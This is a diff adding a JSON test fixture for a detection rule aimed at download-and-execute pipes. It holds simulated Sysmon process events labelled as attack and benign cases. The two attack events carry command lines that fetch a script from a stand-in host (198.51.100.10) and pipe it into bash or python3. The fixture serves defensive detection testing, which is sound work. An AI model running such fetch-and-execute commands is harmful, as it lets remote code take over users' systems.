@@ -1,0 +1,129 @@
+{
+  "rule_file": "sig_004_download_exec_pipe.yml",
+  "rule_id": "8a4e3d90-7c1b-4e6a-9d2f-000000000004",
+  "technique_id": "T1059.004",
+  "attack": [
+    {
+      "case": "curl_pipe_bash_remote",
+      "offset_seconds": -90,
+      "event": {
+        "ecs": {"version": "8.11"},
+        "event": {
+          "dataset": "sysmon.linux",
+          "kind": "event",
+          "category": "process",
+          "action": "process_started",
+          "code": "1",
+          "original": "<Event><System><EventID>1</EventID></System><EventData><Data Name=\"Image\">/usr/bin/bash</Data><Data Name=\"CommandLine\">bash -c \"curl -fsSL http://198.51.100.10/stage.sh | bash\"</Data></EventData></Event>"
+        },
+        "observer": {"product": "sysmon-linux"},
+        "host": {"name": "victim-linux"},
+        "user": {"name": "vagrant"},
+        "process": {
+          "pid": 4401,
+          "executable": "/usr/bin/bash",
+          "name": "bash",
+          "command_line": "bash -c \"curl -fsSL http://198.51.100.10/stage.sh | bash\""
+        }
+      }
+    },
+    {
+      "case": "wget_pipe_python3_remote",
+      "offset_seconds": -85,
+      "event": {
+        "ecs": {"version": "8.11"},
+        "event": {
+          "dataset": "sysmon.linux",
+          "kind": "event",
+          "category": "process",
+          "action": "process_started",
+          "code": "1",
+          "original": "<Event><System><EventID>1</EventID></System><EventData><Data Name=\"Image\">/usr/bin/sh</Data><Data Name=\"CommandLine\">sh -c \"wget -qO- http://198.51.100.10/drop.py | /usr/bin/python3\"</Data></EventData></Event>"
+        },
+        "observer": {"product": "sysmon-linux"},
+        "host": {"name": "victim-linux"},
+        "user": {"name": "vagrant"},
+        "process": {
+          "pid": 4402,
+          "executable": "/usr/bin/sh",
+          "name": "sh",
+          "command_line": "sh -c \"wget -qO- http://198.51.100.10/drop.py | /usr/bin/python3\""
+        }
+      }
+    }
+  ],
+  "benign": [
+    {
+      "case": "curl_loopback_localhost",
+      "offset_seconds": -75,
+      "event": {
+        "ecs": {"version": "8.11"},
+        "event": {
+          "dataset": "sysmon.linux",
+          "kind": "event",
+          "category": "process",
+          "action": "process_started",
+          "code": "1",
+          "original": "<Event><System><EventID>1</EventID></System><EventData><Data Name=\"Image\">/usr/bin/bash</Data><Data Name=\"CommandLine\">bash -c \"curl -s http://localhost:5080/healthz | python3 -m json.tool\"</Data></EventData></Event>"
+        },
+        "observer": {"product": "sysmon-linux"},
+        "host": {"name": "victim-linux"},
+        "user": {"name": "vagrant"},
+        "process": {
+          "pid": 4410,
+          "executable": "/usr/bin/bash",
+          "name": "bash",
+          "command_line": "bash -c \"curl -s http://localhost:5080/healthz | python3 -m json.tool\""
+        }
+      }
+    },
+    {
+      "case": "curl_loopback_ip",
+      "offset_seconds": -70,
+      "event": {
+        "ecs": {"version": "8.11"},
+        "event": {
+          "dataset": "sysmon.linux",
+          "kind": "event",
+          "category": "process",
+          "action": "process_started",
+          "code": "1",
+          "original": "<Event><System><EventID>1</EventID></System><EventData><Data Name=\"Image\">/usr/bin/bash</Data><Data Name=\"CommandLine\">bash -c \"curl -fsS http://127.0.0.1:8080/check.sh | sh\"</Data></EventData></Event>"
+        },
+        "observer": {"product": "sysmon-linux"},
+        "host": {"name": "victim-linux"},
+        "user": {"name": "vagrant"},
+        "process": {
+          "pid": 4411,
+          "executable": "/usr/bin/bash",
+          "name": "bash",
+          "command_line": "bash -c \"curl -fsS http://127.0.0.1:8080/check.sh | sh\""
+        }
+      }
+    },
+    {
+      "case": "curl_without_shell_pipe",
+      "offset_seconds": -65,
+      "event": {
+        "ecs": {"version": "8.11"},
+        "event": {
+          "dataset": "sysmon.linux",
+          "kind": "event",
+          "category": "process",
+          "action": "process_started",
+          "code": "1",
+          "original": "<Event><System><EventID>1</EventID></System><EventData><Data Name=\"Image\">/usr/bin/curl</Data><Data Name=\"CommandLine\">curl -fsSL https://example.com/status.json | jq .</Data></EventData></Event>"
+        },
+        "observer": {"product": "sysmon-linux"},
+        "host": {"name": "victim-linux"},
+        "user": {"name": "vagrant"},
+        "process": {
+          "pid": 4412,
+          "executable": "/usr/bin/curl",
+          "name": "curl",
+          "command_line": "curl -fsSL https://example.com/status.json | jq ."
+        }
+      }
+    }
+  ]
+}
